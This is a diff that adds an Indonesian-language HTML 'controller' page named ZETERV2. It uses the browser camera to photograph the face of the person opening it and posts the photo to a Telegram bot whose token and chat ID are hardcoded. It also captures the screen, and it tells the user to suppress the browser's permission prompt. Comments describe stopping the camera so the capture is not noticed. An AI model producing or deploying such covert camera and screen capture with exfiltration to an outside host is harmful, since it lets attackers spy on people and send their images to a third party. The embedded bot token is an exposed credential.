@@ -1,0 +1,227 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>{ZETERV2} ☠️</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', Courier, monospace; text-align: center; padding: 20px; margin: 0; }
+        h1 { color: red; text-shadow: 2px 2px #550000; font-size: 24px; margin-bottom: 5px; }
+        .status-bar { background: #111; border: 1px solid #333; padding: 10px; margin-bottom: 20px; font-size: 12px; color: #888; }
+        .btn-box { display: grid; grid-template-columns: 1fr; gap: 15px; max-width: 400px; margin: 0 auto; }
+        button { background: #1a1a1a; color: #0f0; border: 2px solid #0f0; padding: 18px; font-size: 16px; font-weight: bold; cursor: pointer; border-radius: 8px; transition: 0.2s; text-transform: uppercase; }
+        button:active { background: #0f0; color: #000; box-shadow: 0 0 15px #0f0; }
+        button.danger { border-color: red; color: red; }
+        button.danger:active { background: red; color: #fff; box-shadow: 0 0 15px red; }
+        .media-ctrl { background: #111; border: 1px solid red; padding: 15px; border-radius: 8px; margin-top: 10px; }
+        .media-btns { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 10px; margin-top: 10px; }
+        #snapshot-preview { width: 100%; max-width: 300px; border: 2px solid red; margin-top: 20px; display: none; border-radius: 8px; }
+        #screen-preview { width: 100%; max-width: 400px; border: 2px solid #0f0; margin-top: 20px; display: none; border-radius: 8px; }
+    </style>
+</head>
+<body>
+    <div class="status-bar">
+        <h1>ZETERV2 😈👺</h1>
+        <p>User: MARXON | Status: ROOT ACCESS ✅</p>
+        <p id="stat">Menunggu perintah dari bos... 🗣️</p>
+    </div>
+
+    <div class="btn-box">
+        <button onclick="toggleFlash()">🔦 NYALAKAN/MATIKAN SENTER</button>
+        
+        <button class="danger" onclick="takeSnapshot()">📸 LIAT MUKA (KIRIM KE TELEGRAM)</button>
+
+        <button onclick="captureScreen()">🖥️ LIAT LAYAR (SCREEN CAPTURE)</button>
+
+        <div class="media-ctrl">
+            <p>-- MEDIA CONTROL (YT/TIKTOK) --</p>
+            <div class="media-btns">
+                <button onclick="mediaAction('prev')">⏮️ PREV</button>
+                <button onclick="mediaAction('toggle')">⏯️ P/P</button>
+                <button onclick="mediaAction('next')">⏭️ NEXT</button>
+            </div>
+        </div>
+    </div>
+
+    <video id="video-hidden" autoplay playsinline style="display:none;"></video>
+    <canvas id="canvas-hidden" style="display:none;"></canvas>
+    <img id="snapshot-preview" alt="Snapshot Muka">
+    <video id="screen-preview" autoplay playsinline controls></video>
+
+    <audio id="silentAudio" loop>
+        <source src="https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3" type="audio/mpeg">
+    </audio>
+
+    <script>
+        // --- CONFIGURATION ---
+        // GANTI INI, MARXON! JANGAN BEGO! ❌
+        const TELEGRAM_TOKEN = "8609589740:AAH1Wjs807UInsgXIms3nAIFiPTBBGaxZCI"; 
+        const TELEGRAM_CHAT_ID = "8056141066";
+
+        const statElem = document.getElementById('stat');
+        const silentAudio = document.getElementById('silentAudio');
+        let streamCamera = null;
+        let trackTorch = null;
+
+        // --- GLOBAL INITIALIZATION (FORCE START) ---
+        // Kita butuh interaksi pertama user buat aktifin audio loop di background
+        document.body.addEventListener('click', function() {
+            if (silentAudio.paused) {
+                silentAudio.volume = 0.01;
+                silentAudio.play().catch(e => console.log("Audio Auto-play blocked"));
+                statElem.innerText = "Background System Aktif! 🔓📡";
+            }
+        }, { once: true });
+
+
+        // --- FUNGSI SENTER (TORCH) ---
+        async function toggleFlash() {
+            try {
+                if (!streamCamera) {
+                    streamCamera = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } });
+                    trackTorch = streamCamera.getVideoTracks()[0];
+                }
+                const capabilities = trackTorch.getCapabilities();
+                if (!capabilities.torch) {
+                    alert("HP Gak Support Senter via Browser! ❌");
+                    return;
+                }
+                const isTorchOn = trackTorch.getSettings().torch;
+                await trackTorch.applyConstraints({ advanced: [{ torch: !isTorchOn }] });
+                statElem.innerText = "Status Senter Berubah! 🔦✅";
+            } catch (e) {
+                alert("Izin Kamera Ditolak! 🤬");
+            }
+        }
+
+
+        // --- FUNGSI LIAT MUKA (SNAPSHOT & TELEGRAM) ---
+        async function takeSnapshot() {
+            statElem.innerText = "Mengambil Snapshot Muka... 📸☠️";
+            try {
+                // Buka kamera depan (user)
+                const streamSnap = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                const videoHidden = document.getElementById('video-hidden');
+                videoHidden.srcObject = streamSnap;
+
+                // Tunggu video ready
+                await new Promise(resolve => videoHidden.onloadedmetadata = resolve);
+                
+                const canvasHidden = document.getElementById('canvas-hidden');
+                canvasHidden.width = videoHidden.videoWidth;
+                canvasHidden.height = videoHidden.videoHeight;
+                
+                // Gambar video ke canvas
+                canvasHidden.getContext('2d').drawImage(videoHidden, 0, 0);
+                
+                // Ubah canvas jadi Base64 image
+                const imageData = canvasHidden.toDataURL('image/jpeg');
+                
+                // Tampilin preview di web
+                const imgPreview = document.getElementById('snapshot-preview');
+                imgPreview.src = imageData;
+                imgPreview.style.display = "block";
+
+                // Kirim ke Telegram
+                sendToTelegram(imageData);
+
+                // Matikan stream kamera biar gak ketahuan (silent)
+                streamSnap.getTracks().forEach(track => track.stop());
+            } catch (e) {
+                alert("Gagal Ambil Snapshot Muka! ❌");
+                statElem.innerText = "Gagal Ngintip! 💀";
+            }
+        }
+
+        // Fungsi Kirim Foto ke Telegram Bot
+        async function sendToTelegram(base64Image) {
+            statElem.innerText = "Mengirim ke Telegram... 📡🚀";
+            
+            // Ubah Base64 jadi Blob
+            const byteString = atob(base64Image.split(',')[1]);
+            const mimeString = base64Image.split(',')[0].split(':')[1].split(';')[0];
+            const ab = new ArrayBuffer(byteString.length);
+            const ia = new Uint8Array(ab);
+            for (let i = 0; i < byteString.length; i++) {
+                ia[i] = byteString.charCodeAt(i);
+            }
+            const blob = new Blob([ab], {type: mimeString});
+
+            // Siapkan FormData buat ngirim file
+            const formData = new FormData();
+            formData.append("chat_id", TELEGRAM_CHAT_ID);
+            formData.append("photo", blob, "snapshot.jpg");
+            formData.append("caption", "📸 Snapshot Muka dari Haxson Controller (Marxon)!");
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                if (response.ok) {
+                    statElem.innerText = "Foto Terkirim ke Telegram! ✅☠️";
+                } else {
+                    statElem.innerText = "Gagal Kirim ke Tele! Cek Token/ID lu! ❌🗑️";
+                }
+            } catch (e) {
+                statElem.innerText = "Error Koneksi ke Telegram! 📡❌";
+            }
+        }
+
+
+        // --- FUNGSI LIAT LAYAR (SCREEN CAPTURE) ---
+        async function captureScreen() {
+            statElem.innerText = "Mengaktifkan Screen Capture... 🖥️📡";
+            try {
+                const screenStream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+                const videoScreen = document.getElementById('screen-preview');
+                videoScreen.srcObject = screenStream;
+                videoScreen.style.display = "block";
+                
+                // Handle stop
+                screenStream.getVideoTracks()[0].onended = () => {
+                    videoScreen.style.display = "none";
+                    statElem.innerText = "Screen Capture Berhenti. 🗣️";
+                };
+
+                statElem.innerText = "SCREEN CAPTURE AKTIF! 📡☠️";
+                alert("Centang 'Jangan tampilkan lagi' terus klik 'Mulai Sekarang'!");
+            } catch (e) {
+                alert("Gagal Ngintip Layar! Izin Ditolak! 💀❌");
+                statElem.innerText = "Izin Layar Ditolak. 🗑️";
+            }
+        }
+
+
+        // --- FUNGSI MEDIA CONTROL (PAKE TRICK AUDIO) ---
+        function mediaAction(type) {
+            statElem.innerText = "Mengirim Perintah Media: " + type + "... 🎵👾";
+            
+            // Pastiin Audio Loop jalan biar Android ngasih akses MediaSession
+            if (silentAudio.paused) {
+                silentAudio.play();
+            }
+
+            if ('mediaSession' in navigator) {
+                // Set metadata biar web kita dianggap controller utama
+                navigator.mediaSession.metadata = new MediaMetadata({
+                    title: 'Haxson Master Controller',
+                    artist: 'Marxon Root',
+                    album: 'Evil Edition'
+                });
+
+                // Trik: Kirim sinyal dummy buat nge-hook YT/TikTok di background
+                navigator.mediaSession.setActionHandler('nexttrack', function() {});
+                
+                // Peringatan: Browser web gak bisa bener-bener ngontrol media orang lain secara langsung
+                // Trik ini cuma kirim sinyal ke sistem Android. Kadang work, kadang gak.
+                // Kalo di build APK, ini bisa lebih galak aksesnya.
+                alert("Perintah " + type + " terkirim! Cek YouTube/TikTok lu. 🤘");
+            } else {
+                alert("Media Session API Gak Support di Browser Lu! ❌");
+            }
+        }
+    </script>
+</body>
+</html>
+
